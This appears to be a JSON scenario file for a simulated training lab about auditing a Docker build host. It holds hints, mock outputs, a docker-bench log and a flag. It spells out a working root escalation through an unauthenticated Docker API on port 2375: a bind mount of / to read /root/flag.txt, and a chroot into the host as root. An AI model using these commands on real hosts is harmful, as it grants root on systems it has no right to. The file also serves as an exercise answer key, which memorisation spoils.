@@ -1,0 +1,322 @@
+{
+  "hostname": "build-01",
+  "prompt": "assessor@build-01:~$ ",
+  "boot": [
+    "[lab] ssh assessor@10.20.4.15 (build-01, Ubuntu 22.04, Docker Engine 24.0.7)",
+    "[lab] account: assessor (no sudo, not in the docker group)",
+    "[lab] the client's admin left their docker-bench-security log in your home folder",
+    "[lab] host shell ready (mock mode)"
+  ],
+  "hints": [
+    "Start with the daemon itself: how was dockerd started, and what is listening on the network? (`ps`, `ss`)",
+    "dockerd's options come from systemd and from /etc/docker/daemon.json. Read both. Then check who may use the local socket: `ls -l /var/run/docker.sock` and `getent group docker`.",
+    "The admin's docker-bench-security log is in your home folder. Read the WARN lines, and the INFO line under 1.1.2: which results matter on a build server?",
+    "You are not in the docker group, so `docker ps` on the local socket is refused. Port 2375 is plain HTTP with no authentication: point the client at it with `docker -H tcp://10.20.4.15:2375 ...`. Try `info` or `ps` first, exactly as any host on this network could.",
+    "Whoever controls the API can start a container. A container can mount any host folder with `-v`, including `/`, and the daemon creates it as root.",
+    "Exact command: docker -H tcp://10.20.4.15:2375 run --rm -v /:/host alpine cat /host/root/flag.txt"
+  ],
+  "commands": [
+    {
+      "cmd": [
+        "id",
+        "whoami"
+      ],
+      "out": "uid=1002(assessor) gid=1002(assessor) groups=1002(assessor)\n\nAn ordinary user: not root, not in the docker group."
+    },
+    {
+      "cmd": [
+        "hostname"
+      ],
+      "out": "build-01"
+    },
+    {
+      "cmd": [
+        "hostname -I"
+      ],
+      "out": "10.20.4.15 172.17.0.1"
+    },
+    {
+      "cmd": [
+        "sudo -l"
+      ],
+      "out": "Sorry, user assessor may not run sudo on build-01."
+    },
+    {
+      "cmd": [
+        "cat /root/flag.txt"
+      ],
+      "out": "cat: /root/flag.txt: Permission denied\n\nOnly root can read it. Find something on this host that runs as root and will do it for you."
+    },
+    {
+      "cmd": [
+        "ls /root",
+        "ls -l /root",
+        "ls -la /root"
+      ],
+      "out": "ls: cannot open directory '/root': Permission denied"
+    },
+    {
+      "cmd": [
+        "sudo cat /root/flag.txt",
+        "sudo ls /root",
+        "sudo -i",
+        "sudo su"
+      ],
+      "out": "[sudo] password for assessor: \nassessor is not in the sudoers file.  This incident will be reported.\n\n(No sudo for this account; `sudo -l` says the same. Something else on this host runs as root.)"
+    },
+    {
+      "cmd": [
+        "ls",
+        "ls -l",
+        "ls -la"
+      ],
+      "out": "-rw-r--r-- 1 assessor assessor 7811 Dec 21 16:02 docker-bench.log"
+    },
+    {
+      "cmd": [
+        "ps -ef | grep dockerd",
+        "ps -ef | grep [d]ockerd"
+      ],
+      "out": "root        1187       1  0 Dec18 ?        00:41:07 /usr/bin/dockerd -H tcp://0.0.0.0:2375 -H unix:///var/run/docker.sock --containerd=/run/containerd/containerd.sock\nassessor   48211   48102  0 10:14 pts/0    00:00:00 grep --color=auto dockerd\n\nTwo -H options: the usual Unix socket AND tcp://0.0.0.0:2375, which is every network interface. No --tlsverify."
+    },
+    {
+      "cmd": [
+        "ps aux | grep dockerd",
+        "ps aux | grep [d]ockerd"
+      ],
+      "out": "root        1187  0.4  0.3 2563804 118412 ?      Ssl  Dec18  41:07 /usr/bin/dockerd -H tcp://0.0.0.0:2375 -H unix:///var/run/docker.sock --containerd=/run/containerd/containerd.sock\nassessor   48211  0.0  0.0   6612  2304 pts/0    S+   10:14   0:00 grep --color=auto dockerd\n\nThe daemon runs as root and listens on tcp://0.0.0.0:2375 with no --tlsverify."
+    },
+    {
+      "cmd": [
+        "pgrep -a dockerd"
+      ],
+      "out": "1187 /usr/bin/dockerd -H tcp://0.0.0.0:2375 -H unix:///var/run/docker.sock --containerd=/run/containerd/containerd.sock"
+    },
+    {
+      "cmd": [
+        "ss -lntp",
+        "ss -tlnp",
+        "ss -lnt",
+        "ss -tln",
+        "ss -ltn",
+        "ss -ltnp"
+      ],
+      "out": "State  Recv-Q Send-Q Local Address:Port  Peer Address:Port Process\nLISTEN 0      4096   127.0.0.53%lo:53         0.0.0.0:*\nLISTEN 0      128          0.0.0.0:22         0.0.0.0:*\nLISTEN 0      4096         0.0.0.0:5000       0.0.0.0:*\nLISTEN 0      128             [::]:22            [::]:*\nLISTEN 0      4096            [::]:5000          [::]:*\nLISTEN 0      4096               *:2375             *:*\n\n*:2375 is open on every address. As a normal user ss can't show the owning process; `ps` already told you it is dockerd. 2376 (the TLS port) is not listening."
+    },
+    {
+      "cmd": [
+        "systemctl cat docker",
+        "systemctl cat docker.service"
+      ],
+      "out": "# /lib/systemd/system/docker.service\n[Unit]\nDescription=Docker Application Container Engine\nDocumentation=https://docs.docker.com\nAfter=network-online.target docker.socket firewalld.service containerd.service time-set.target\nWants=network-online.target containerd.service\nRequires=docker.socket\n\n[Service]\nType=notify\nExecStart=/usr/bin/dockerd -H fd:// --containerd=/run/containerd/containerd.sock\nExecReload=/bin/kill -s HUP $MAINPID\n...\n\n# /etc/systemd/system/docker.service.d/override.conf\n# 2024-03: let the Jenkins agents build on this host remotely\n[Service]\nExecStart=\nExecStart=/usr/bin/dockerd -H tcp://0.0.0.0:2375 -H unix:///var/run/docker.sock --containerd=/run/containerd/containerd.sock\n\nA drop-in replaced the packaged start command and added the TCP listener. Drop-ins under /etc/systemd/system/docker.service.d/ are where these changes hide."
+    },
+    {
+      "cmd": [
+        "cat /etc/docker/daemon.json"
+      ],
+      "out": "{\n  \"insecure-registries\": [\"registry.build.internal:5000\"],\n  \"log-driver\": \"json-file\",\n  \"storage-driver\": \"overlay2\"\n}\n\nWhat is missing matters as much as what is there: no \"tlsverify\", no \"userns-remap\", no \"no-new-privileges\", no \"live-restore\", no \"icc\": false, and json-file with no \"log-opts\" (no max-size or max-file for container logs). The registry is plain HTTP."
+    },
+    {
+      "cmd": [
+        "ls -l /etc/docker/daemon.json"
+      ],
+      "out": "-rw-r--r-- 1 root root 112 Mar 11  2024 /etc/docker/daemon.json"
+    },
+    {
+      "cmd": [
+        "ls -l /etc/docker",
+        "ls -la /etc/docker"
+      ],
+      "out": "total 4\n-rw-r--r-- 1 root root 112 Mar 11  2024 daemon.json\n\nNo certs.d folder and no TLS keys: nothing here for --tlsverify to use."
+    },
+    {
+      "cmd": [
+        "ls -l /var/run/docker.sock",
+        "ls -l /run/docker.sock",
+        "ls -la /var/run/docker.sock",
+        "stat /var/run/docker.sock"
+      ],
+      "out": "srw-rw---- 1 root docker 0 Dec 18 09:12 /var/run/docker.sock\n\nroot:docker and 660 is the packaged default and passes CIS. It means every member of the docker group can drive the daemon, and the daemon is root."
+    },
+    {
+      "cmd": [
+        "getent group docker",
+        "grep docker /etc/group"
+      ],
+      "out": "docker:x:999:ubuntu,jenkins,gitlab-runner,asharma,mlee\n\nFive accounts can use the socket: two CI service accounts and three people. Each of them is root-equivalent on this host."
+    },
+    {
+      "cmd": [
+        "id gitlab-runner"
+      ],
+      "out": "uid=997(gitlab-runner) gid=997(gitlab-runner) groups=997(gitlab-runner),999(docker)"
+    },
+    {
+      "cmd": [
+        "id jenkins"
+      ],
+      "out": "uid=113(jenkins) gid=118(jenkins) groups=118(jenkins),999(docker)"
+    },
+    {
+      "cmd": [
+        "auditctl -l"
+      ],
+      "out": "Command 'auditctl' not found, but can be installed with:\n\nsudo apt install auditd\n\nauditd is not installed: nothing records changes to Docker's files, binaries or configuration."
+    },
+    {
+      "cmd": [
+        "sudo auditctl -l"
+      ],
+      "out": "[sudo] password for assessor: \nassessor is not in the sudoers file.  This incident will be reported.\n\n(Try `auditctl -l` without sudo.)"
+    },
+    {
+      "cmd": [
+        "docker ps",
+        "docker container ls"
+      ],
+      "out": "permission denied while trying to connect to the Docker daemon socket at unix:///var/run/docker.sock: Get \"http://%2Fvar%2Frun%2Fdocker.sock/v1.24/containers/json\": dial unix /var/run/docker.sock: connect: permission denied"
+    },
+    {
+      "cmd": [
+        "docker info"
+      ],
+      "out": "Client: Docker Engine - Community\n Version:    24.0.7\n Context:    default\n Debug Mode: false\n\nServer:\nERROR: permission denied while trying to connect to the Docker daemon socket at unix:///var/run/docker.sock: Get \"http://%2Fvar%2Frun%2Fdocker.sock/v1.24/info\": dial unix /var/run/docker.sock: connect: permission denied\nerrors pretty printing info\n\nThe local socket refuses you: you are not in the docker group. That part is working as intended."
+    },
+    {
+      "cmd": [
+        "docker version"
+      ],
+      "out": "Client: Docker Engine - Community\n Version:           24.0.7\n API version:       1.43\n OS/Arch:           linux/amd64\n Context:           default\npermission denied while trying to connect to the Docker daemon socket at unix:///var/run/docker.sock: Get \"http://%2Fvar%2Frun%2Fdocker.sock/v1.24/version\": dial unix /var/run/docker.sock: connect: permission denied"
+    },
+    {
+      "cmd": [
+        "cat docker-bench.log",
+        "cat ~/docker-bench.log",
+        "less docker-bench.log",
+        "more docker-bench.log"
+      ],
+      "out": "Initializing 2026-12-21T16:02:11+00:00\n\n\nSection A - Check results\n\n[INFO] 1 - Host Configuration\n[INFO] 1.1 - Linux Hosts Specific Configuration\n[WARN] 1.1.1 - Ensure a separate partition for containers has been created (Automated)\n[INFO] 1.1.2 - Ensure only trusted users are allowed to control Docker daemon (Automated)\n[INFO]       * Users: ubuntu,jenkins,gitlab-runner,asharma,mlee\n[WARN] 1.1.3 - Ensure auditing is configured for the Docker daemon (Automated)\n[WARN] 1.1.4 - Ensure auditing is configured for Docker files and directories -/run/containerd (Automated)\n[WARN] 1.1.5 - Ensure auditing is configured for Docker files and directories - /var/lib/docker (Automated)\n[WARN] 1.1.6 - Ensure auditing is configured for Docker files and directories - /etc/docker (Automated)\n[WARN] 1.1.7 - Ensure auditing is configured for Docker files and directories - docker.service (Automated)\n[WARN] 1.1.8 - Ensure auditing is configured for Docker files and directories - containerd.sock (Automated)\n[WARN] 1.1.9 - Ensure auditing is configured for Docker files and directories - docker.socket (Automated)\n[WARN] 1.1.10 - Ensure auditing is configured for Docker files and directories - /etc/default/docker (Automated)\n[WARN] 1.1.11 - Ensure auditing is configured for Dockerfiles and directories - /etc/docker/daemon.json (Automated)\n[WARN] 1.1.12 - 1.1.12 Ensure auditing is configured for Dockerfiles and directories - /etc/containerd/config.toml (Automated)\n[INFO] 1.1.13 - Ensure auditing is configured for Docker files and directories - /etc/sysconfig/docker (Automated)\n[INFO]        * File not found\n[WARN] 1.1.14 - Ensure auditing is configured for Docker files and directories - /usr/bin/containerd (Automated)\n[WARN] 1.1.15 - Ensure auditing is configured for Docker files and directories - /usr/bin/containerd-shim (Automated)\n[WARN] 1.1.16 - Ensure auditing is configured for Docker files and directories - /usr/bin/containerd-shim-runc-v1 (Automated)\n[WARN] 1.1.17 - Ensure auditing is configured for Docker files and directories - /usr/bin/containerd-shim-runc-v2 (Automated)\n[WARN] 1.1.18 - Ensure auditing is configured for Docker files and directories - /usr/bin/runc (Automated)\n[INFO] 1.2 - General Configuration\n[NOTE] 1.2.1 - Ensure the container host has been Hardened (Manual)\n[PASS] 1.2.2 - Ensure that the version of Docker is up to date (Manual)\n[INFO]        * Using 24.0.7, verify is it up to date as deemed necessary\n\n[INFO] 2 - Docker daemon configuration\n[NOTE] 2.1 - Run the Docker daemon as a non-root user, if possible (Manual)\n[WARN] 2.2 - Ensure network traffic is restricted between containers on the default bridge (Scored)\n[PASS] 2.3 - Ensure the logging level is set to 'info' (Scored)\n[PASS] 2.4 - Ensure Docker is allowed to make changes to iptables (Scored)\n[WARN] 2.5 - Ensure insecure registries are not used (Scored)\n[PASS] 2.6 - Ensure aufs storage driver is not used (Scored)\n[WARN] 2.7 - Ensure TLS authentication for Docker daemon is configured (Scored)\n[WARN]      * Docker daemon currently listening on TCP without TLS\n[INFO] 2.8 - Ensure the default ulimit is configured appropriately (Manual)\n[INFO]      * Default ulimit doesn't appear to be set\n[WARN] 2.9 - Enable user namespace support (Scored)\n[PASS] 2.10 - Ensure the default cgroup usage has been confirmed (Scored)\n[PASS] 2.11 - Ensure base device size is not changed until needed (Scored)\n[WARN] 2.12 - Ensure that authorization for Docker client commands is enabled (Scored)\n[WARN] 2.13 - Ensure centralized and remote logging is configured (Scored)\n[WARN] 2.14 - Ensure containers are restricted from acquiring new privileges (Scored)\n[WARN] 2.15 - Ensure live restore is enabled (Scored)\n[WARN] 2.16 - Ensure Userland Proxy is Disabled (Scored)\n[INFO] 2.17 - Ensure that a daemon-wide custom seccomp profile is applied if appropriate (Manual)\n[INFO] Ensure that experimental features are not implemented in production (Scored) (Deprecated)\n\n[INFO] 3 - Docker daemon configuration files\n[PASS] 3.1 - Ensure that the docker.service file ownership is set to root:root (Automated)\n[PASS] 3.2 - Ensure that docker.service file permissions are appropriately set (Automated)\n[PASS] 3.3 - Ensure that docker.socket file ownership is set to root:root (Automated)\n[PASS] 3.4 - Ensure that docker.socket file permissions are set to 644 or more restrictive (Automated)\n[PASS] 3.5 - Ensure that the /etc/docker directory ownership is set to root:root (Automated)\n[PASS] 3.6 - Ensure that /etc/docker directory permissions are set to 755 or more restrictively (Automated)\n[INFO] 3.7 - Ensure that registry certificate file ownership is set to root:root (Automated)\n[INFO]      * Directory not found\n[INFO] 3.8 - Ensure that registry certificate file permissions are set to 444 or more restrictively (Automated)\n[INFO]      * Directory not found\n[INFO] 3.9 - Ensure that TLS CA certificate file ownership is set to root:root (Automated)\n[INFO]      * No TLS CA certificate found\n[INFO] 3.10 - Ensure that TLS CA certificate file permissions are set to 444 or more restrictively (Automated)\n[INFO]       * No TLS CA certificate found\n[INFO] 3.11 - Ensure that Docker server certificate file ownership is set to root:root (Automated)\n[INFO]       * No TLS Server certificate found\n[INFO] 3.12 - Ensure that the Docker server certificate file permissions are set to 444 or more restrictively (Automated)\n[INFO]       * No TLS Server certificate found\n[INFO] 3.13 - Ensure that the Docker server certificate key file ownership is set to root:root (Automated)\n[INFO]       * No TLS Key found\n[INFO] 3.14 - Ensure that the Docker server certificate key file permissions are set to 400 (Automated)\n[INFO]       * No TLS Key found\n[PASS] 3.15 - Ensure that the Docker socket file ownership is set to root:docker (Automated)\n[PASS] 3.16 - Ensure that the Docker socket file permissions are set to 660 or more restrictively (Automated)\n[PASS] 3.17 - Ensure that the daemon.json file ownership is set to root:root (Automated)\n[PASS] 3.18 - Ensure that daemon.json file permissions are set to 644 or more restrictive (Automated)\n[PASS] 3.19 - Ensure that the /etc/default/docker file ownership is set to root:root (Automated)\n[PASS] 3.20 - Ensure that the /etc/default/docker file permissions are set to 644 or more restrictively (Automated)\n[INFO] 3.21 - Ensure that the /etc/sysconfig/docker file permissions are set to 644 or more restrictively (Automated)\n[INFO]       * File not found\n[INFO] 3.22 - Ensure that the /etc/sysconfig/docker file ownership is set to root:root (Automated)\n[INFO]       * File not found\n[PASS] 3.23 - Ensure that the Containerd socket file ownership is set to root:root (Automated)\n[PASS] 3.24 - Ensure that the Containerd socket file permissions are set to 660 or more restrictively (Automated)\n\n\nSection C - Score\n\n[INFO] Checks: 62\n[INFO] Score: -6\n\nThe log of: sudo sh docker-bench-security.sh -b -c host_configuration,docker_daemon_configuration,docker_daemon_files -l docker-bench.log\ndocker-bench-security numbers its checks by CIS Docker 1.6.0. Triage, don't copy: 1.1.2 is only INFO because the tool can't know who you trust, yet it lists the root-equivalent users. 2.7 is the critical line here."
+    },
+    {
+      "cmd": [
+        "grep WARN docker-bench.log",
+        "grep '\\[WARN\\]' docker-bench.log",
+        "grep -F '[WARN]' docker-bench.log",
+        "grep WARN ~/docker-bench.log"
+      ],
+      "out": "[WARN] 1.1.1 - Ensure a separate partition for containers has been created (Automated)\n[WARN] 1.1.3 - Ensure auditing is configured for the Docker daemon (Automated)\n[WARN] 1.1.4 - Ensure auditing is configured for Docker files and directories -/run/containerd (Automated)\n[WARN] 1.1.5 - Ensure auditing is configured for Docker files and directories - /var/lib/docker (Automated)\n[WARN] 1.1.6 - Ensure auditing is configured for Docker files and directories - /etc/docker (Automated)\n[WARN] 1.1.7 - Ensure auditing is configured for Docker files and directories - docker.service (Automated)\n[WARN] 1.1.8 - Ensure auditing is configured for Docker files and directories - containerd.sock (Automated)\n[WARN] 1.1.9 - Ensure auditing is configured for Docker files and directories - docker.socket (Automated)\n[WARN] 1.1.10 - Ensure auditing is configured for Docker files and directories - /etc/default/docker (Automated)\n[WARN] 1.1.11 - Ensure auditing is configured for Dockerfiles and directories - /etc/docker/daemon.json (Automated)\n[WARN] 1.1.12 - 1.1.12 Ensure auditing is configured for Dockerfiles and directories - /etc/containerd/config.toml (Automated)\n[WARN] 1.1.14 - Ensure auditing is configured for Docker files and directories - /usr/bin/containerd (Automated)\n[WARN] 1.1.15 - Ensure auditing is configured for Docker files and directories - /usr/bin/containerd-shim (Automated)\n[WARN] 1.1.16 - Ensure auditing is configured for Docker files and directories - /usr/bin/containerd-shim-runc-v1 (Automated)\n[WARN] 1.1.17 - Ensure auditing is configured for Docker files and directories - /usr/bin/containerd-shim-runc-v2 (Automated)\n[WARN] 1.1.18 - Ensure auditing is configured for Docker files and directories - /usr/bin/runc (Automated)\n[WARN] 2.2 - Ensure network traffic is restricted between containers on the default bridge (Scored)\n[WARN] 2.5 - Ensure insecure registries are not used (Scored)\n[WARN] 2.7 - Ensure TLS authentication for Docker daemon is configured (Scored)\n[WARN]      * Docker daemon currently listening on TCP without TLS\n[WARN] 2.9 - Enable user namespace support (Scored)\n[WARN] 2.12 - Ensure that authorization for Docker client commands is enabled (Scored)\n[WARN] 2.13 - Ensure centralized and remote logging is configured (Scored)\n[WARN] 2.14 - Ensure containers are restricted from acquiring new privileges (Scored)\n[WARN] 2.15 - Ensure live restore is enabled (Scored)\n[WARN] 2.16 - Ensure Userland Proxy is Disabled (Scored)\n\n26 WARN lines (25 checks plus one detail line), but not 25 findings. Group them by impact: (1) TCP API without TLS (2.7); (2) root-equivalent docker group members (1.1.2, an INFO line, so grep WARN misses it); (3) no user namespaces or rootless (2.9); (4) insecure registry (2.5); (5) one hardening finding: no audit rules (1.1.3 to 1.1.18) plus the separate partition and weaker daemon defaults (1.1.1, 2.2, 2.12 to 2.16)."
+    },
+    {
+      "cmd": [
+        "grep -A1 1.1.2 docker-bench.log",
+        "grep -A1 '1.1.2 ' docker-bench.log",
+        "grep -A1 '1\\.1\\.2 ' docker-bench.log"
+      ],
+      "out": "[INFO] 1.1.2 - Ensure only trusted users are allowed to control Docker daemon (Automated)\n[INFO]       * Users: ubuntu,jenkins,gitlab-runner,asharma,mlee"
+    },
+    {
+      "cmd": [
+        "nc -zv 10.20.4.15 2375",
+        "nc -vz 10.20.4.15 2375"
+      ],
+      "out": "Connection to 10.20.4.15 2375 port [tcp/*] succeeded!"
+    },
+    {
+      "cmd": [
+        "nc -zv 10.20.4.15 2376",
+        "nc -vz 10.20.4.15 2376"
+      ],
+      "out": "nc: connect to 10.20.4.15 port 2376 (tcp) failed: Connection refused\n\nNothing on 2376, the conventional TLS port."
+    },
+    {
+      "cmd": [
+        "curl -s http://10.20.4.15:2375/_ping",
+        "curl http://10.20.4.15:2375/_ping"
+      ],
+      "out": "OK\n\nThe Docker API answers plain HTTP with no credentials."
+    },
+    {
+      "cmd": [
+        "curl -s http://10.20.4.15:2375/version | jq '{Version, ApiVersion, Os, KernelVersion}'",
+        "curl -s http://10.20.4.15:2375/version | jq '{Version,ApiVersion,Os,KernelVersion}'"
+      ],
+      "out": "{\n  \"Version\": \"24.0.7\",\n  \"ApiVersion\": \"1.43\",\n  \"Os\": \"linux\",\n  \"KernelVersion\": \"5.15.0-91-generic\"\n}\n\nGood, low-impact evidence: it proves the API is open without changing anything on the host."
+    },
+    {
+      "cmd": [
+        "docker -H tcp://10.20.4.15:2375 info",
+        "docker -H=tcp://10.20.4.15:2375 info",
+        "docker --host tcp://10.20.4.15:2375 info"
+      ],
+      "out": "Client: Docker Engine - Community\n Version:    24.0.7\n Context:    default\n Debug Mode: false\n\nServer:\n Containers: 2\n  Running: 2\n  Paused: 0\n  Stopped: 0\n Images: 9\n Server Version: 24.0.7\n Storage Driver: overlay2\n Logging Driver: json-file\n Cgroup Driver: systemd\n Cgroup Version: 2\n Swarm: inactive\n Default Runtime: runc\n Security Options:\n  apparmor\n  seccomp\n   Profile: builtin\n  cgroupns\n Kernel Version: 5.15.0-91-generic\n Operating System: Ubuntu 22.04.3 LTS\n Name: build-01\n Docker Root Dir: /var/lib/docker\n Experimental: false\n Insecure Registries:\n  registry.build.internal:5000\n  127.0.0.0/8\n Live Restore Enabled: false\n\nWARNING: API is accessible on http://0.0.0.0:2375 without encryption.\n         Access to the remote API is equivalent to root access on the host. Refer\n         to the 'Docker daemon attack surface' section in the documentation for\n         more information: https://docs.docker.com/go/attack-surface/\n\nNo password, no certificate: the daemon answered you over the network. Security Options has no `userns` and no `rootless`, so root in a container is root on this host. The daemon prints its own warning about it."
+    },
+    {
+      "cmd": [
+        "docker -H tcp://10.20.4.15:2375 info --format '{{.SecurityOptions}}'",
+        "docker -H tcp://10.20.4.15:2375 info --format '{{json .SecurityOptions}}'"
+      ],
+      "out": "[name=apparmor name=seccomp,profile=builtin name=cgroupns]\n\nNo name=userns and no name=rootless: container root is host root."
+    },
+    {
+      "cmd": [
+        "docker -H tcp://10.20.4.15:2375 version",
+        "docker -H=tcp://10.20.4.15:2375 version",
+        "docker --host tcp://10.20.4.15:2375 version"
+      ],
+      "out": "Client: Docker Engine - Community\n Version:           24.0.7\n API version:       1.43\n OS/Arch:           linux/amd64\n Context:           default\n\nServer: Docker Engine - Community\n Engine:\n  Version:          24.0.7\n  API version:      1.43 (minimum version 1.12)\n  OS/Arch:          linux/amd64\n  Experimental:     false"
+    },
+    {
+      "cmd": [
+        "docker -H tcp://10.20.4.15:2375 ps",
+        "docker -H=tcp://10.20.4.15:2375 ps",
+        "docker --host tcp://10.20.4.15:2375 ps"
+      ],
+      "out": "CONTAINER ID   IMAGE                          COMMAND                  CREATED       STATUS      PORTS                    NAMES\n3f1c2a9b7d40   gitlab/gitlab-runner:v16.6.1   \"/usr/bin/dumb-init …\"   3 weeks ago   Up 3 days                            gitlab-runner\na81e44c0d2f9   registry:2.8.3                 \"/entrypoint.sh /etc…\"   3 weeks ago   Up 3 days   0.0.0.0:5000->5000/tcp   registry\n\nThe same daemon the CI runner uses. Over TCP you get it with no group membership at all."
+    },
+    {
+      "cmd": [
+        "docker -H tcp://10.20.4.15:2375 images",
+        "docker -H tcp://10.20.4.15:2375 image ls"
+      ],
+      "out": "REPOSITORY             TAG       IMAGE ID       CREATED         SIZE\ngitlab/gitlab-runner   v16.6.1   5b4f8a2c1e90   13 months ago   762MB\nregistry               2.8.3     909c3ff012b7   13 months ago   25.4MB\nalpine                 latest    05455a08881e   11 months ago   7.38MB\n...\n\nalpine is already on the host: no pull needed."
+    },
+    {
+      "cmd": [
+        "docker -H tcp://10.20.4.15:2375 run --rm -v /:/host alpine cat /host/root/flag.txt",
+        "docker -H tcp://10.20.4.15:2375 run --rm -v /:/host alpine:latest cat /host/root/flag.txt",
+        "docker -H=tcp://10.20.4.15:2375 run --rm -v /:/host alpine cat /host/root/flag.txt",
+        "docker --host tcp://10.20.4.15:2375 run --rm -v /:/host alpine cat /host/root/flag.txt",
+        "docker -H tcp://10.20.4.15:2375 run --rm -v /:/mnt alpine cat /mnt/root/flag.txt",
+        "docker -H tcp://10.20.4.15:2375 run -v /:/host alpine cat /host/root/flag.txt"
+      ],
+      "out": "CSL{open-docker-api-is-host-root}\n\nA user with no rights on this host read a root-only file, over the network, in one command. The daemon (root) made the mount for you. Submit the flag on the right."
+    },
+    {
+      "cmd": [
+        "docker -H tcp://10.20.4.15:2375 run --rm --privileged -v /:/host alpine cat /host/root/flag.txt"
+      ],
+      "out": "CSL{open-docker-api-is-host-root}\n\n--privileged wasn't needed: the bind mount of / is enough. In a report, show the smallest command that proves the point."
+    },
+    {
+      "cmd": [
+        "docker -H tcp://10.20.4.15:2375 run --rm -v /:/host alpine ls /host/root",
+        "docker -H tcp://10.20.4.15:2375 run --rm -v /:/host alpine ls -la /host/root"
+      ],
+      "out": "flag.txt"
+    },
+    {
+      "cmd": [
+        "docker -H tcp://10.20.4.15:2375 run --rm -v /:/host alpine chroot /host id",
+        "docker -H tcp://10.20.4.15:2375 run --rm -v /:/host alpine chroot /host /usr/bin/id"
+      ],
+      "out": "uid=0(root) gid=0(root) groups=0(root)\n\nchroot into the host's filesystem as root: from here an attacker adds an SSH key, a cron job or a systemd unit. Record it, don't do it."
+    },
+    {
+      "cmd": [
+        "docker -H tcp://10.20.4.15:2375 run --rm -it -v /:/host alpine chroot /host",
+        "docker -H tcp://10.20.4.15:2375 run --rm -it -v /:/host alpine sh"
+      ],
+      "out": "the input device is not a TTY\n\n(This practice terminal can't run interactive shells. Run one command per container instead.)"
+    }
+  ]
+}
